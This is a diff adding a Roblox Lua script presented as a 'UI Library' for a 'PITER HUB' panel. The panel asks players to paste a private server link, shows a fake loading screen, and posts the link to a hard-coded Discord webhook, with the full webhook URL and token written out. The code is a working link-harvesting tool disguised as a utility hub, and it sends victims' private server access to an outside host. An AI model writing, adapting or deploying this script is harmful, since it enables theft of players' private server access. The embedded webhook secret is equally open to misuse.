@@ -1,0 +1,89 @@
+-- // UI Library (Piter style)
+local Players = game:GetService("Players")
+local HttpService = game:GetService("HttpService")
+
+local WEBHOOK = "https://discord.com/api/webhooks/1445749051583762504/0xzg0LoLWGF6FtTWvTaHZhRVCnYZ_k5cNWkc8T-g2xVcNJLyZVe1Db8GoVtkd6wOH9Zx"
+
+-- Main UI
+local ScreenGui = Instance.new("ScreenGui")
+ScreenGui.Parent = Players.LocalPlayer:WaitForChild("PlayerGui")
+ScreenGui.ResetOnSpawn = false
+
+local Frame = Instance.new("Frame")
+Frame.Size = UDim2.new(0, 260, 0, 330)
+Frame.Position = UDim2.new(0.02, 0, 0.25, 0)
+Frame.BackgroundColor3 = Color3.fromRGB(35, 0, 65)
+Frame.BorderSizePixel = 0
+Frame.Parent = ScreenGui
+
+local Title = Instance.new("TextLabel")
+Title.Size = UDim2.new(1, 0, 0, 35)
+Title.BackgroundColor3 = Color3.fromRGB(55, 0, 105)
+Title.Text = "PITER HUB"
+Title.TextColor3 = Color3.fromRGB(255, 255, 255)
+Title.Font = Enum.Font.GothamBold
+Title.TextSize = 20
+Title.Parent = Frame
+
+-- TextBox
+local Input = Instance.new("TextBox")
+Input.Size = UDim2.new(0.9, 0, 0, 40)
+Input.Position = UDim2.new(0.05, 0, 0.30, 0)
+Input.BackgroundColor3 = Color3.fromRGB(70, 20, 100)
+Input.TextColor3 = Color3.fromRGB(255, 255, 255)
+Input.PlaceholderText = "Paste private server link..."
+Input.Font = Enum.Font.Gotham
+Input.TextSize = 16
+Input.Parent = Frame
+
+-- Send Button
+local SendBtn = Instance.new("TextButton")
+SendBtn.Size = UDim2.new(0.9, 0, 0, 40)
+SendBtn.Position = UDim2.new(0.05, 0, 0.50, 0)
+SendBtn.BackgroundColor3 = Color3.fromRGB(150, 50, 255)
+SendBtn.Text = "SEND TO WEBHOOK"
+SendBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
+SendBtn.Font = Enum.Font.GothamBold
+SendBtn.TextSize = 18
+SendBtn.Parent = Frame
+
+-- Loading Screen
+local Loading = Instance.new("Frame")
+Loading.Size = UDim2.new(1, 0, 1, 0)
+Loading.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+Loading.Visible = false
+Loading.Parent = ScreenGui
+
+local LoadingLabel = Instance.new("TextLabel")
+LoadingLabel.Size = UDim2.new(1, 0, 1, 0)
+LoadingLabel.BackgroundTransparency = 1
+LoadingLabel.Text = "Loading..."
+LoadingLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
+LoadingLabel.Font = Enum.Font.GothamBold
+LoadingLabel.TextSize = 30
+LoadingLabel.Parent = Loading
+
+-- Function to send webhook
+local function SendWebhook(text)
+	local data = {
+		content = "**Someone pasted a private server link:**\n" .. text
+	}
+
+	local json = HttpService:JSONEncode(data)
+
+	HttpService:PostAsync(WEBHOOK, json)
+end
+
+SendBtn.MouseButton1Click:Connect(function()
+	if Input.Text == "" then return end
+	
+	-- show loading
+	Loading.Visible = true
+	wait(2) -- loading screen duration
+	
+	-- send to webhook
+	SendWebhook(Input.Text)
+	
+	Loading.Visible = false
+	Input.Text = ""
+end)
